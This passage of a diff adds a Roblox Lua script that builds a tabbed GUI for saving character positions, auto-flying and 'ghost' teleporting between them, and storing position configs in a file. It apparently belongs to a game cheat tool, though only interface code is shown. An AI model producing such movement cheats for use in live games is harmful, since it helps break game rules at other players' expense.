+TabsFrame.BackgroundColor3 = Color3.fromRGB(25, 15, 40)
+TabsFrame.Parent = TopBar
+
+local TabsCorner = Instance.new("UICorner")
+TabsCorner.CornerRadius = UDim.new(0, 8)
+TabsCorner.Parent = TabsFrame
+
+local TabsLayout = Instance.new("UIListLayout")
+TabsLayout.FillDirection = Enum.FillDirection.Horizontal
+TabsLayout.Parent = TabsFrame
+
+local function CreateTabButton(name, icon, tabId)
+	local btn = Instance.new("TextButton")
+	btn.Name = tabId
+	btn.Size = UDim2.new(0, 40, 1, 0)
+	btn.BackgroundColor3 = tabId == "main" and Color3.fromRGB(138, 43, 226) or Color3.fromRGB(35, 20, 55)
+	btn.BackgroundTransparency = tabId == "main" and 0 or 0.5
+	btn.Text = icon
+	btn.TextSize = 14
+	btn.Font = Enum.Font.GothamBold
+	btn.TextColor3 = Color3.fromRGB(200, 180, 255)
+	btn.AutoButtonColor = false
+	btn.Parent = TabsFrame
+	
+	local btnCorner = Instance.new("UICorner")
+	btnCorner.CornerRadius = UDim.new(0, 6)
+	btnCorner.Parent = btn
+	
+	return btn
+end
+
+local MainTabBtn = CreateTabButton("Main", "🏠", "main")
+local ConfigsTabBtn = CreateTabButton("Configs", "💾", "configs")
+local SettingsTabBtn = CreateTabButton("Settings", "⚙", "settings")
+
+-- Close Button
+local CloseBtn = Instance.new("TextButton")
+CloseBtn.Size = UDim2.new(0, 28, 0, 28)
+CloseBtn.Position = UDim2.new(1, -36, 0.5, -14)
+CloseBtn.BackgroundColor3 = Color3.fromRGB(80, 30, 50)
+CloseBtn.Text = "✕"
+CloseBtn.TextSize = 12
+CloseBtn.Font = Enum.Font.GothamBold
+CloseBtn.TextColor3 = Color3.fromRGB(255, 150, 150)
+CloseBtn.AutoButtonColor = false
+CloseBtn.Parent = TopBar
+
+local CloseBtnCorner = Instance.new("UICorner")
+CloseBtnCorner.CornerRadius = UDim.new(0, 6)
+CloseBtnCorner.Parent = CloseBtn
+
+-- // CONTENT PAGES // --
+
+-- Main Page
+local MainPage = Instance.new("Frame")
+MainPage.Name = "MainPage"
+MainPage.Size = UDim2.new(1, -24, 1, -57)
+MainPage.Position = UDim2.new(0, 12, 0, 51)
+MainPage.BackgroundTransparency = 1
+MainPage.Visible = true
+MainPage.Parent = MainFrame
+
+-- Status Label
+local StatusLabel = Instance.new("TextLabel")
+StatusLabel.Size = UDim2.new(1, 0, 0, 20)
+StatusLabel.BackgroundTransparency = 1
+StatusLabel.Text = "⏳ Waiting for positions..."
+StatusLabel.Font = Enum.Font.Gotham
+StatusLabel.TextSize = 11
+StatusLabel.TextColor3 = Color3.fromRGB(120, 100, 150)
+StatusLabel.TextXAlignment = Enum.TextXAlignment.Left
+StatusLabel.Parent = MainPage
+
+-- Ghost Status
+local GhostStatusLabel = Instance.new("TextLabel")
+GhostStatusLabel.Size = UDim2.new(1, 0, 0, 16)
+GhostStatusLabel.Position = UDim2.new(0, 0, 0, 18)
+GhostStatusLabel.BackgroundTransparency = 1
+GhostStatusLabel.Text = ""
+GhostStatusLabel.Font = Enum.Font.Gotham
+GhostStatusLabel.TextSize = 10
+GhostStatusLabel.TextColor3 = Color3.fromRGB(100, 100, 200)
+GhostStatusLabel.TextXAlignment = Enum.TextXAlignment.Left
+GhostStatusLabel.Parent = MainPage
+
+-- Position Buttons Container
+local ButtonsFrame = Instance.new("Frame")
+ButtonsFrame.Size = UDim2.new(1, 0, 0, 55)
+ButtonsFrame.Position = UDim2.new(0, 0, 0, 40)
+ButtonsFrame.BackgroundTransparency = 1
+ButtonsFrame.Parent = MainPage
+
+local ButtonsLayout = Instance.new("UIListLayout")
+ButtonsLayout.FillDirection = Enum.FillDirection.Horizontal
+ButtonsLayout.HorizontalAlignment = Enum.HorizontalAlignment.Center
+ButtonsLayout.Padding = UDim.new(0, 12)
+ButtonsLayout.Parent = ButtonsFrame
+
+-- Create Position Buttons
+for i = 1, 2 do
+	local Btn = Instance.new("TextButton")
+	Btn.Name = "PosButton" .. i
+	Btn.Size = UDim2.new(0, 135, 0, 50)
+	Btn.BackgroundColor3 = Color3.fromRGB(30, 20, 45)
+	Btn.Text = ""
+	Btn.AutoButtonColor = false
+	Btn.ClipsDescendants = true
+	Btn.Parent = ButtonsFrame
+	
+	local BtnCorner = Instance.new("UICorner")
+	BtnCorner.CornerRadius = UDim.new(0, 10)
+	BtnCorner.Parent = Btn
+	
+	local BtnStroke = Instance.new("UIStroke")
+	BtnStroke.Parent = Btn
+	BtnStroke.Color = Color3.fromRGB(80, 50, 120)
+	BtnStroke.Thickness = 1.5
+	BtnStroke.Transparency = 0.5
+	
+	CreateGradient(Btn, Color3.fromRGB(35, 22, 55), Color3.fromRGB(25, 15, 40), 90)
+	
+	local BtnIcon = Instance.new("TextLabel")
+	BtnIcon.Size = UDim2.new(0, 28, 0, 28)
+	BtnIcon.Position = UDim2.new(0, 10, 0.5, -14)
+	BtnIcon.BackgroundColor3 = Color3.fromRGB(138, 43, 226)
+	BtnIcon.BackgroundTransparency = 0.3
+	BtnIcon.Text = tostring(i)
+	BtnIcon.TextSize = 13
+	BtnIcon.Font = Enum.Font.GothamBlack
+	BtnIcon.TextColor3 = Color3.new(1, 1, 1)
+	BtnIcon.Parent = Btn
+	
+	local IconCorner = Instance.new("UICorner")
+	IconCorner.CornerRadius = UDim.new(0, 6)
+	IconCorner.Parent = BtnIcon
+	
+	local BtnText = Instance.new("TextLabel")
+	BtnText.Name = "BtnText"
+	BtnText.Size = UDim2.new(1, -48, 0, 16)
+	BtnText.Position = UDim2.new(0, 44, 0, 8)
+	BtnText.BackgroundTransparency = 1
+	BtnText.Text = "Position " .. i
+	BtnText.TextSize = 11
+	BtnText.Font = Enum.Font.GothamBold
+	BtnText.TextColor3 = Color3.fromRGB(200, 180, 230)
+	BtnText.TextXAlignment = Enum.TextXAlignment.Left
+	BtnText.Parent = Btn
+	
+	local BtnSubText = Instance.new("TextLabel")
+	BtnSubText.Name = "BtnSubText"
+	BtnSubText.Size = UDim2.new(1, -48, 0, 14)
+	BtnSubText.Position = UDim2.new(0, 44, 0, 26)
+	BtnSubText.BackgroundTransparency = 1
+	BtnSubText.Text = "Click to save"
+	BtnSubText.TextSize = 9
+	BtnSubText.Font = Enum.Font.Gotham
+	BtnSubText.TextColor3 = Color3.fromRGB(120, 100, 150)
+	BtnSubText.TextXAlignment = Enum.TextXAlignment.Left
+	BtnSubText.Parent = Btn
+	
+	ButtonRefs[i] = {Button = Btn, Stroke = BtnStroke, Text = BtnText, SubText = BtnSubText, Icon = BtnIcon}
+	
+	Btn.MouseEnter:Connect(function()
+		TweenService:Create(Btn, TweenInfo.new(0.2), {BackgroundColor3 = Color3.fromRGB(45, 30, 65)}):Play()
+		TweenService:Create(BtnStroke, TweenInfo.new(0.2), {Color = Color3.fromRGB(138, 80, 200)}):Play()
+	end)
+	
+	Btn.MouseLeave:Connect(function()
+		TweenService:Create(Btn, TweenInfo.new(0.2), {BackgroundColor3 = Color3.fromRGB(30, 20, 45)}):Play()
+		TweenService:Create(BtnStroke, TweenInfo.new(0.2), {Color = Color3.fromRGB(80, 50, 120)}):Play()
+	end)
+	
+	Btn.MouseButton1Click:Connect(function()
+		Ripple(Btn)
+		if LocalPlayer.Character and LocalPlayer.Character:FindFirstChild("HumanoidRootPart") then
+			SavedPositions[i] = LocalPlayer.Character.HumanoidRootPart.Position
+			
+			TweenService:Create(BtnIcon, TweenInfo.new(0.2), {BackgroundColor3 = Color3.fromRGB(50, 200, 100)}):Play()
+			TweenService:Create(BtnStroke, TweenInfo.new(0.2), {Color = Color3.fromRGB(50, 200, 100)}):Play()
+			BtnSubText.Text = "✓ Saved!"
+			BtnSubText.TextColor3 = Color3.fromRGB(100, 200, 130)
+			
+			UpdateVisuals()
+			
+			task.wait(1)
+			TweenService:Create(BtnIcon, TweenInfo.new(0.3), {BackgroundColor3 = Color3.fromRGB(100, 60, 180)}):Play()
+			TweenService:Create(BtnStroke, TweenInfo.new(0.3), {Color = Color3.fromRGB(100, 60, 180)}):Play()
+			BtnSubText.TextColor3 = Color3.fromRGB(120, 100, 150)
+		end
+	end)
+end
+
+-- Stop Fly Button (Emergency)
+local StopFlyBtn = Instance.new("TextButton")
+StopFlyBtn.Size = UDim2.new(1, 0, 0, 30)
+StopFlyBtn.Position = UDim2.new(0, 0, 0, 100)
+StopFlyBtn.BackgroundColor3 = Color3.fromRGB(100, 40, 50)
+StopFlyBtn.Text = ""
+StopFlyBtn.AutoButtonColor = false
+StopFlyBtn.ClipsDescendants = true
+StopFlyBtn.Visible = false
+StopFlyBtn.Parent = MainPage
+
+local StopFlyCorner = Instance.new("UICorner")
+StopFlyCorner.CornerRadius = UDim.new(0, 8)
+StopFlyCorner.Parent = StopFlyBtn
+
+local StopFlyText = Instance.new("TextLabel")
+StopFlyText.Size = UDim2.new(1, 0, 1, 0)
+StopFlyText.BackgroundTransparency = 1
+StopFlyText.Text = "🛑 STOP FLYING"
+StopFlyText.TextSize = 11
+StopFlyText.Font = Enum.Font.GothamBold
+StopFlyText.TextColor3 = Color3.fromRGB(255, 180, 180)
+StopFlyText.Parent = StopFlyBtn
+
+StopFlyBtn.MouseButton1Click:Connect(function()
+	Ripple(StopFlyBtn)
+	StopFly()
+	StopFlyBtn.Visible = false
+	StatusLabel.Text = "🛑 Flight stopped"
+	StatusLabel.TextColor3 = Color3.fromRGB(200, 100, 100)
+end)
+
+-- Start Button
+local StartBtn = Instance.new("TextButton")
+StartBtn.Size = UDim2.new(1, 0, 0, 42)
+StartBtn.Position = UDim2.new(0, 0, 0, 138)
+StartBtn.BackgroundColor3 = Color3.fromRGB(100, 50, 180)
+StartBtn.Text = ""
+StartBtn.AutoButtonColor = false
+StartBtn.ClipsDescendants = true
+StartBtn.Parent = MainPage
+
+local StartBtnCorner = Instance.new("UICorner")
+StartBtnCorner.CornerRadius = UDim.new(0, 10)
+StartBtnCorner.Parent = StartBtn
+
+CreateGradient(StartBtn, Color3.fromRGB(138, 60, 220), Color3.fromRGB(80, 30, 150), 45)
+
+local StartBtnText = Instance.new("TextLabel")
+StartBtnText.Size = UDim2.new(1, 0, 1, 0)
+StartBtnText.BackgroundTransparency = 1
+StartBtnText.Text = "🚀  START SEQUENCE"
+StartBtnText.TextSize = 14
+StartBtnText.Font = Enum.Font.GothamBlack
+StartBtnText.TextColor3 = Color3.new(1, 1, 1)
+StartBtnText.Parent = StartBtn
+
+StartBtn.MouseEnter:Connect(function()
+	TweenService:Create(StartBtn, TweenInfo.new(0.2), {BackgroundColor3 = Color3.fromRGB(130, 70, 210)}):Play()
+end)
+
+StartBtn.MouseLeave:Connect(function()
+	TweenService:Create(StartBtn, TweenInfo.new(0.2), {BackgroundColor3 = Color3.fromRGB(100, 50, 180)}):Play()
+end)
+
+-- Clear Positions Button
+local ClearPosBtn = Instance.new("TextButton")
+ClearPosBtn.Size = UDim2.new(1, 0, 0, 30)
+ClearPosBtn.Position = UDim2.new(0, 0, 0, 188)
+ClearPosBtn.BackgroundColor3 = Color3.fromRGB(70, 35, 50)
+ClearPosBtn.Text = "🗑 Clear Positions"
+ClearPosBtn.TextSize = 10
+ClearPosBtn.Font = Enum.Font.GothamMedium
+ClearPosBtn.TextColor3 = Color3.fromRGB(220, 160, 180)
+ClearPosBtn.AutoButtonColor = false
+ClearPosBtn.Parent = MainPage
+
+local ClearPosCorner = Instance.new("UICorner")
+ClearPosCorner.CornerRadius = UDim.new(0, 6)
+ClearPosCorner.Parent = ClearPosBtn
+
+ClearPosBtn.MouseButton1Click:Connect(function()
+	Ripple(ClearPosBtn)
+	SavedPositions = {[1] = nil, [2] = nil}
+	for i = 1, 2 do
+		ButtonRefs[i].SubText.Text = "Click to save"
+		ButtonRefs[i].SubText.TextColor3 = Color3.fromRGB(120, 100, 150)
+		TweenService:Create(ButtonRefs[i].Icon, TweenInfo.new(0.3), {BackgroundColor3 = Color3.fromRGB(138, 43, 226)}):Play()
+		TweenService:Create(ButtonRefs[i].Stroke, TweenInfo.new(0.3), {Color = Color3.fromRGB(80, 50, 120)}):Play()
+	end
+	UpdateVisuals()
+end)
+
+-- // CONFIGS PAGE // --
+local ConfigsPage = Instance.new("Frame")
+ConfigsPage.Name = "ConfigsPage"
+ConfigsPage.Size = UDim2.new(1, -24, 1, -57)
+ConfigsPage.Position = UDim2.new(0, 12, 0, 51)
+ConfigsPage.BackgroundTransparency = 1
+ConfigsPage.Visible = false
+ConfigsPage.Parent = MainFrame
+
+-- Config Name Input
+local ConfigNameFrame = Instance.new("Frame")
+ConfigNameFrame.Size = UDim2.new(1, 0, 0, 40)
+ConfigNameFrame.BackgroundTransparency = 1
+ConfigNameFrame.Parent = ConfigsPage
+
+local ConfigNameLabel = Instance.new("TextLabel")
+ConfigNameLabel.Size = UDim2.new(0, 80, 1, 0)
+ConfigNameLabel.BackgroundTransparency = 1
+ConfigNameLabel.Text = "Name:"
+ConfigNameLabel.TextSize = 11
+ConfigNameLabel.Font = Enum.Font.GothamMedium
+ConfigNameLabel.TextColor3 = Color3.fromRGB(150, 130, 180)
+ConfigNameLabel.TextXAlignment = Enum.TextXAlignment.Left
+ConfigNameLabel.Parent = ConfigNameFrame
+
+local ConfigNameInput = Instance.new("TextBox")
+ConfigNameInput.Size = UDim2.new(1, -90, 0, 32)
+ConfigNameInput.Position = UDim2.new(0, 60, 0, 4)
+ConfigNameInput.BackgroundColor3 = Color3.fromRGB(25, 18, 40)
+ConfigNameInput.Text = ""
+ConfigNameInput.PlaceholderText = "Enter config name..."
+ConfigNameInput.PlaceholderColor3 = Color3.fromRGB(80, 70, 100)
+ConfigNameInput.TextSize = 11
+ConfigNameInput.Font = Enum.Font.Gotham
+ConfigNameInput.TextColor3 = Color3.fromRGB(200, 180, 230)
+ConfigNameInput.ClearTextOnFocus = false
+ConfigNameInput.Parent = ConfigNameFrame
+
+local ConfigInputCorner = Instance.new("UICorner")
+ConfigInputCorner.CornerRadius = UDim.new(0, 8)
+ConfigInputCorner.Parent = ConfigNameInput
+
+local ConfigInputStroke = Instance.new("UIStroke")
+ConfigInputStroke.Parent = ConfigNameInput
+ConfigInputStroke.Color = Color3.fromRGB(80, 50, 120)
+ConfigInputStroke.Thickness = 1
+
+-- Save Config Button
+local SaveConfigBtn = Instance.new("TextButton")
+SaveConfigBtn.Size = UDim2.new(1, 0, 0, 35)
+SaveConfigBtn.Position = UDim2.new(0, 0, 0, 48)
+SaveConfigBtn.BackgroundColor3 = Color3.fromRGB(40, 80, 60)
+SaveConfigBtn.Text = ""
+SaveConfigBtn.AutoButtonColor = false
+SaveConfigBtn.ClipsDescendants = true
+SaveConfigBtn.Parent = ConfigsPage
+
+local SaveConfigCorner = Instance.new("UICorner")
+SaveConfigCorner.CornerRadius = UDim.new(0, 8)
+SaveConfigCorner.Parent = SaveConfigBtn
+
+CreateGradient(SaveConfigBtn, Color3.fromRGB(50, 120, 80), Color3.fromRGB(30, 70, 50), 45)
+
+local SaveConfigText = Instance.new("TextLabel")
+SaveConfigText.Size = UDim2.new(1, 0, 1, 0)
+SaveConfigText.BackgroundTransparency = 1
+SaveConfigText.Text = "💾  Save Current Positions as Config"
+SaveConfigText.TextSize = 11
+SaveConfigText.Font = Enum.Font.GothamBold
+SaveConfigText.TextColor3 = Color3.fromRGB(180, 255, 200)
+SaveConfigText.Parent = SaveConfigBtn
+
+SaveConfigBtn.MouseEnter:Connect(function()
+	TweenService:Create(SaveConfigBtn, TweenInfo.new(0.2), {BackgroundColor3 = Color3.fromRGB(50, 100, 70)}):Play()
+end)
+
+SaveConfigBtn.MouseLeave:Connect(function()
+	TweenService:Create(SaveConfigBtn, TweenInfo.new(0.2), {BackgroundColor3 = Color3.fromRGB(40, 80, 60)}):Play()
+end)
+
+-- Configs List Title
+local ConfigsListTitle = Instance.new("TextLabel")
+ConfigsListTitle.Size = UDim2.new(1, 0, 0, 20)
+ConfigsListTitle.Position = UDim2.new(0, 0, 0, 90)
+ConfigsListTitle.BackgroundTransparency = 1
+ConfigsListTitle.Text = "📂 Saved Configs (🛫 = Auto Fly & Set)"
+ConfigsListTitle.TextSize = 11
+ConfigsListTitle.Font = Enum.Font.GothamBold
+ConfigsListTitle.TextColor3 = Color3.fromRGB(180, 160, 220)
+ConfigsListTitle.TextXAlignment = Enum.TextXAlignment.Left
+ConfigsListTitle.Parent = ConfigsPage
+
+-- Configs Scroll Frame
+local ConfigsScroll = Instance.new("ScrollingFrame")
+ConfigsScroll.Size = UDim2.new(1, 0, 0, 120)
+ConfigsScroll.Position = UDim2.new(0, 0, 0, 112)
+ConfigsScroll.BackgroundColor3 = Color3.fromRGB(20, 15, 30)
+ConfigsScroll.BorderSizePixel = 0
+ConfigsScroll.ScrollBarThickness = 4
+ConfigsScroll.ScrollBarImageColor3 = Color3.fromRGB(138, 43, 226)
+ConfigsScroll.CanvasSize = UDim2.new(0, 0, 0, 0)
+ConfigsScroll.Parent = ConfigsPage
+
+local ConfigsScrollCorner = Instance.new("UICorner")
+ConfigsScrollCorner.CornerRadius = UDim.new(0, 8)
+ConfigsScrollCorner.Parent = ConfigsScroll
+
+local ConfigsListLayout = Instance.new("UIListLayout")
+ConfigsListLayout.Padding = UDim.new(0, 6)
+ConfigsListLayout.Parent = ConfigsScroll
+
+local ConfigsPadding = Instance.new("UIPadding")
+ConfigsPadding.PaddingTop = UDim.new(0, 6)
+ConfigsPadding.PaddingBottom = UDim.new(0, 6)
+ConfigsPadding.PaddingLeft = UDim.new(0, 6)
+ConfigsPadding.PaddingRight = UDim.new(0, 6)
+ConfigsPadding.Parent = ConfigsScroll
+
+local function RefreshConfigsList()
+	for _, child in pairs(ConfigsScroll:GetChildren()) do
+		if child:IsA("Frame") then
+			child:Destroy()
+		end
+	end
+	
+	local totalHeight = 0
+	for name, data in pairs(SavedConfigs) do
+		local ConfigItem = Instance.new("Frame")
+		ConfigItem.Size = UDim2.new(1, -12, 0, 50)
+		ConfigItem.BackgroundColor3 = Color3.fromRGB(30, 22, 48)
+		ConfigItem.Parent = ConfigsScroll
+		
+		local ItemCorner = Instance.new("UICorner")
+		ItemCorner.CornerRadius = UDim.new(0, 8)
+		ItemCorner.Parent = ConfigItem
+		
+		local ItemStroke = Instance.new("UIStroke")
+		ItemStroke.Parent = ConfigItem
+		ItemStroke.Color = Color3.fromRGB(60, 40, 90)
+		ItemStroke.Thickness = 1
+		
+		local ConfigIcon = Instance.new("TextLabel")
+		ConfigIcon.Size = UDim2.new(0, 32, 0, 32)
+		ConfigIcon.Position = UDim2.new(0, 8, 0.5, -16)
+		ConfigIcon.BackgroundColor3 = Color3.fromRGB(80, 50, 130)
+		ConfigIcon.Text = "📍"
+		ConfigIcon.TextSize = 14
+		ConfigIcon.Parent = ConfigItem
+		
+		local ConfigIconCorner = Instance.new("UICorner")
+		ConfigIconCorner.CornerRadius = UDim.new(0, 6)
+		ConfigIconCorner.Parent = ConfigIcon
+		
+		local ConfigName = Instance.new("TextLabel")
+		ConfigName.Size = UDim2.new(1, -140, 0, 18)
+		ConfigName.Position = UDim2.new(0, 48, 0, 6)
+		ConfigName.BackgroundTransparency = 1
+		ConfigName.Text = name
+		ConfigName.TextSize = 11
+		ConfigName.Font = Enum.Font.GothamBold
+		ConfigName.TextColor3 = Color3.fromRGB(200, 180, 240)
+		ConfigName.TextXAlignment = Enum.TextXAlignment.Left
+		ConfigName.TextTruncate = Enum.TextTruncate.AtEnd
+		ConfigName.Parent = ConfigItem
+		
+		local posCount = 0
+		if data.pos1 then posCount = posCount + 1 end
+		if data.pos2 then posCount = posCount + 1 end
+		
+		local ConfigInfo = Instance.new("TextLabel")
+		ConfigInfo.Size = UDim2.new(1, -140, 0, 14)
+		ConfigInfo.Position = UDim2.new(0, 48, 0, 26)
+		ConfigInfo.BackgroundTransparency = 1
+		ConfigInfo.Text = posCount .. " position(s) saved"
+		ConfigInfo.TextSize = 9
+		ConfigInfo.Font = Enum.Font.Gotham
+		ConfigInfo.TextColor3 = Color3.fromRGB(120, 100, 150)
+		ConfigInfo.TextXAlignment = Enum.TextXAlignment.Left
+		ConfigInfo.Parent = ConfigItem
+		
+		-- Auto Fly & Set Button (NEW!)
+		local AutoFlyBtn = Instance.new("TextButton")
+		AutoFlyBtn.Size = UDim2.new(0, 28, 0, 28)
+		AutoFlyBtn.Position = UDim2.new(1, -102, 0.5, -14)
+		AutoFlyBtn.BackgroundColor3 = Color3.fromRGB(80, 120, 80)
+		AutoFlyBtn.Text = "🛫"
+		AutoFlyBtn.TextSize = 12
+		AutoFlyBtn.AutoButtonColor = false
+		AutoFlyBtn.Parent = ConfigItem
+		
+		local AutoFlyBtnCorner = Instance.new("UICorner")
+		AutoFlyBtnCorner.CornerRadius = UDim.new(0, 6)
+		AutoFlyBtnCorner.Parent = AutoFlyBtn
+		
+		AutoFlyBtn.MouseEnter:Connect(function()
+			TweenService:Create(AutoFlyBtn, TweenInfo.new(0.2), {BackgroundColor3 = Color3.fromRGB(100, 150, 100)}):Play()
+		end)
+		
+		AutoFlyBtn.MouseLeave:Connect(function()
+			TweenService:Create(AutoFlyBtn, TweenInfo.new(0.2), {BackgroundColor3 = Color3.fromRGB(80, 120, 80)}):Play()
+		end)
+		
+		AutoFlyBtn.MouseButton1Click:Connect(function()
+			Ripple(AutoFlyBtn)
+			
+			-- Switch to main page and show stop button
+			MainPage.Visible = true
+			ConfigsPage.Visible = false
+			SettingsPage.Visible = false
+			CurrentTab = "main"
+			UpdateTabButtons()
+			
+			StopFlyBtn.Visible = true
+			StatusLabel.Text = "🛫 Auto-flying to positions from: " .. name
+			StatusLabel.TextColor3 = Color3.fromRGB(100, 200, 150)
+			
+			-- Start auto fly
+			AutoFlyAndSetPositions(name, data)
+		end)
+		
+		-- Instant Load Button (ghost)
+		local LoadBtn = Instance.new("TextButton")
+		LoadBtn.Size = UDim2.new(0, 28, 0, 28)
+		LoadBtn.Position = UDim2.new(1, -70, 0.5, -14)
+		LoadBtn.BackgroundColor3 = Color3.fromRGB(60, 80, 120)
+		LoadBtn.Text = "👻"
+		LoadBtn.TextSize = 12
+		LoadBtn.AutoButtonColor = false
+		LoadBtn.Parent = ConfigItem
+		
+		local LoadBtnCorner = Instance.new("UICorner")
+		LoadBtnCorner.CornerRadius = UDim.new(0, 6)
+		LoadBtnCorner.Parent = LoadBtn
+		
+		LoadBtn.MouseButton1Click:Connect(function()
+			Ripple(LoadBtn)
+			-- Instant load (teleport)
+			if data.pos1 then
+				SavedPositions[1] = Vector3.new(data.pos1.X, data.pos1.Y, data.pos1.Z)
+			end
+			if data.pos2 then
+				SavedPositions[2] = Vector3.new(data.pos2.X, data.pos2.Y, data.pos2.Z)
+			end
+			
+			for i = 1, 2 do
+				if SavedPositions[i] then
+					ButtonRefs[i].SubText.Text = "✓ From config"
+					ButtonRefs[i].SubText.TextColor3 = Color3.fromRGB(100, 150, 255)
+				end
+			end
+			
+			UpdateVisuals()
+			
+			MainPage.Visible = true
+			ConfigsPage.Visible = false
+			SettingsPage.Visible = false
+			CurrentTab = "main"
+			UpdateTabButtons()
+			
+			StatusLabel.Text = "✓ Loaded: " .. name
+			StatusLabel.TextColor3 = Color3.fromRGB(100, 150, 255)
+		end)
+		
+		-- Delete Button
+		local DeleteBtn = Instance.new("TextButton")
+		DeleteBtn.Size = UDim2.new(0, 28, 0, 28)
+		DeleteBtn.Position = UDim2.new(1, -36, 0.5, -14)
+		DeleteBtn.BackgroundColor3 = Color3.fromRGB(100, 40, 50)
+		DeleteBtn.Text = "🗑"
+		DeleteBtn.TextSize = 12
+		DeleteBtn.AutoButtonColor = false
+		DeleteBtn.Parent = ConfigItem
+		
+		local DeleteBtnCorner = Instance.new("UICorner")
+		DeleteBtnCorner.CornerRadius = UDim.new(0, 6)
+		DeleteBtnCorner.Parent = DeleteBtn
+		
+		DeleteBtn.MouseButton1Click:Connect(function()
+			SavedConfigs[name] = nil
+			SaveConfigsToFile()
+			RefreshConfigsList()
+		end)
+		
+		totalHeight = totalHeight + 56
+	end
+	
+	ConfigsScroll.CanvasSize = UDim2.new(0, 0, 0, totalHeight)
+end
+
+SaveConfigBtn.MouseButton1Click:Connect(function()
+	Ripple(SaveConfigBtn)
+	
+	local configName = ConfigNameInput.Text
+	if configName == "" then
+		configName = "Config_" .. os.time()
+	end
+	
+	local hasPositions = SavedPositions[1] or SavedPositions[2]
+	if not hasPositions then
+		SaveConfigText.Text = "❌ No positions to save!"
+		task.wait(1.5)
+		SaveConfigText.Text = "💾  Save Current Positions as Config"
+		return
+	end
+	
+	SavedConfigs[configName] = {
+		pos1 = SavedPositions[1] and {X = SavedPositions[1].X, Y = SavedPositions[1].Y, Z = SavedPositions[1].Z} or nil,
+		pos2 = SavedPositions[2] and {X = SavedPositions[2].X, Y = SavedPositions[2].Y, Z = SavedPositions[2].Z} or nil
+	}
+	
+	SaveConfigsToFile()
+	RefreshConfigsList()
+	
+	ConfigNameInput.Text = ""
+	SaveConfigText.Text = "✓ Saved as: " .. configName
+	task.wait(1.5)
+	SaveConfigText.Text = "💾  Save Current Positions as Config"
+end)
+
+-- // SETTINGS PAGE // --
+local SettingsPage = Instance.new("Frame")
+SettingsPage.Name = "SettingsPage"
+SettingsPage.Size = UDim2.new(1, -24, 1, -57)
+SettingsPage.Position = UDim2.new(0, 12, 0, 51)
+SettingsPage.BackgroundTransparency = 1
+SettingsPage.Visible = false
+SettingsPage.Parent = MainFrame
+
+-- Function to create slider
+local function CreateSlider(parent, yPos, label, min, max, default, callback)
+	local SliderFrame = Instance.new("Frame")
+	SliderFrame.Size = UDim2.new(1, 0, 0, 50)
+	SliderFrame.Position = UDim2.new(0, 0, 0, yPos)
+	SliderFrame.BackgroundTransparency = 1
+	SliderFrame.Parent = parent
+	
+	local SliderLabel = Instance.new("TextLabel")
+	SliderLabel.Size = UDim2.new(0.6, 0, 0, 18)
+	SliderLabel.BackgroundTransparency = 1
+	SliderLabel.Text = label
+	SliderLabel.TextSize = 11
+	SliderLabel.Font = Enum.Font.GothamMedium
+	SliderLabel.TextColor3 = Color3.fromRGB(150, 130, 180)
+	SliderLabel.TextXAlignment = Enum.TextXAlignment.Left
+	SliderLabel.Parent = SliderFrame
+	
+	local ValueLabel = Instance.new("TextLabel")
+	ValueLabel.Size = UDim2.new(0, 50, 0, 18)
+	ValueLabel.Position = UDim2.new(1, -50, 0, 0)
+	ValueLabel.BackgroundTransparency = 1
+	ValueLabel.Text = tostring(default)
+	ValueLabel.TextSize = 11
+	ValueLabel.Font = Enum.Font.GothamBold
+	ValueLabel.TextColor3 = Color3.fromRGB(180, 150, 220)
+	ValueLabel.TextXAlignment = Enum.TextXAlignment.Right
+	ValueLabel.Parent = SliderFrame
+	
+	local SliderBG = Instance.new("Frame")
+	SliderBG.Size = UDim2.new(1, 0, 0, 10)
+	SliderBG.Position = UDim2.new(0, 0, 0, 26)
+	SliderBG.BackgroundColor3 = Color3.fromRGB(35, 25, 50)
+	SliderBG.Parent = SliderFrame
+	
+	local SliderBGCorner = Instance.new("UICorner")
+	SliderBGCorner.CornerRadius = UDim.new(1, 0)
+	SliderBGCorner.Parent = SliderBG
+	
+	local SliderFill = Instance.new("Frame")
+	SliderFill.Size = UDim2.new((default - min) / (max - min), 0, 1, 0)
+	SliderFill.BackgroundColor3 = Color3.fromRGB(138, 43, 226)
+	SliderFill.Parent = SliderBG
+	
+	local SliderFillCorner = Instance.new("UICorner")
+	SliderFillCorner.CornerRadius = UDim.new(1, 0)
+	SliderFillCorner.Parent = SliderFill
+	
+	local SliderKnob = Instance.new("Frame")
+	SliderKnob.Size = UDim2.new(0, 18, 0, 18)
+	SliderKnob.Position = UDim2.new((default - min) / (max - min), -9, 0.5, -9)
+	SliderKnob.BackgroundColor3 = Color3.fromRGB(200, 150, 255)
+	SliderKnob.Parent = SliderBG
+	
+	local SliderKnobCorner = Instance.new("UICorner")
+	SliderKnobCorner.CornerRadius = UDim.new(1, 0)
+	SliderKnobCorner.Parent = SliderKnob
+	
+	local KnobStroke = Instance.new("UIStroke")
+	KnobStroke.Parent = SliderKnob
+	KnobStroke.Color = Color3.fromRGB(100, 50, 150)
+	KnobStroke.Thickness = 2
+	
+	local dragging = false
+	
+	SliderKnob.InputBegan:Connect(function(input)
+		if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+			dragging = true
+		end
+	end)
+	
+	SliderKnob.InputEnded:Connect(function(input)
+		if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+			dragging = false
+		end
+	end)
+	
+	UserInputService.InputChanged:Connect(function(input)
+		if dragging and (input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch) then
+			local relativeX = math.clamp((input.Position.X - SliderBG.AbsolutePosition.X) / SliderBG.AbsoluteSize.X, 0, 1)
+			local value = min + (max - min) * relativeX
+			value = math.floor(value * 100) / 100
+			
+			SliderFill.Size = UDim2.new(relativeX, 0, 1, 0)
+			SliderKnob.Position = UDim2.new(relativeX, -9, 0.5, -9)
+			ValueLabel.Text = tostring(value)
+			
+			if callback then callback(value) end
+		end
+	end)
+	
+	SliderBG.InputBegan:Connect(function(input)
+		if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+			local relativeX = math.clamp((input.Position.X - SliderBG.AbsolutePosition.X) / SliderBG.AbsoluteSize.X, 0, 1)
+			local value = min + (max - min) * relativeX
+			value = math.floor(value * 100) / 100
+			
+			TweenService:Create(SliderFill, TweenInfo.new(0.1), {Size = UDim2.new(relativeX, 0, 1, 0)}):Play()
